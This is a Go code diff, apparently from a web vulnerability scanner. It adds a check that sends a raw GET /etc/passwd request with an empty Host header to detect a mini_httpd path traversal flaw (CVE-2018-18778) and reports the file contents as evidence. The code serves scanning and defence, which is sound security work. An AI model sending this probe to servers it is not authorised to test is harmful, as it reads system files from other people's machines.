@@ -273,6 +273,36 @@ func webinf(ctx context.Context, env *engine.Env, dirs []string) *finding.Findin
 	return nil
 }
 
+// emptyHost asks for /etc/passwd with an empty Host header: a server in
+// virtual host mode that opens <host>/<path> under its root opens
+// /etc/passwd itself (mini_httpd before 1.30, CVE-2018-18778). The
+// request is written by hand (Go's client won't send an empty Host).
+func emptyHost(ctx context.Context, env *engine.Env) *finding.Finding {
+	const raw = "/etc/passwd"
+	hdr := "GET " + raw + " HTTP/1.1\r\nHost: \r\nUser-Agent: " + env.HTTP.UserAgent() +
+		"\r\nAccept: */*\r\nConnection: close\r\n\r\n"
+	u := *env.Target
+	u.Path, u.RawPath, u.RawQuery = raw, "", ""
+	req := &http.Request{Method: http.MethodGet, URL: &u, Proto: "HTTP/1.1", ProtoMajor: 1, ProtoMinor: 1,
+		Header: http.Header{"Host": {""}}}
+	ex, err := env.HTTP.SendRaw(ctx, env.Target, []byte(hdr), req)
+	if err != nil || ex.Response.StatusCode != http.StatusOK {
+		return nil
+	}
+	m := staticPasswd.Find(ex.Body)
+	if m == nil {
+		return nil
+	}
+	ev := ex.Evidence()
+	ev.Payload = "GET /etc/passwd with an empty Host header"
+	ev.Highlight = string(m)
+	ev.Data = map[string]string{"technique": "empty-host", "file": "/etc/passwd",
+		"shown": "/etc/passwd was served for a request whose Host header was empty: the server joined the empty host " +
+			"name to the path and opened the absolute path"}
+	return &finding.Finding{RuleID: ruleStaticTraversal, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: u.String(), Method: http.MethodGet, Parameter: "Host", ParameterIn: "header"}, Evidence: ev}
+}
+
 // listing asks for raw, sent as written, and returns the answer when it's
 // a listing of /etc.
 func listing(ctx context.Context, env *engine.Env, raw string) *httpx.Exchange {
@@ -350,6 +380,10 @@ func (StaticTraversal) Run(ctx context.Context, env *engine.Env) error {
 		return nil
 	}
 	java := stack.Of(env).Shows(stack.Language, "java")
+	if f := emptyHost(ctx, env); f != nil {
+		env.Emit(*f)
+		return nil
+	}
 	if f := rewriteTruncation(ctx, env, prefixes); f != nil {
 		env.Emit(*f)
 		return nil
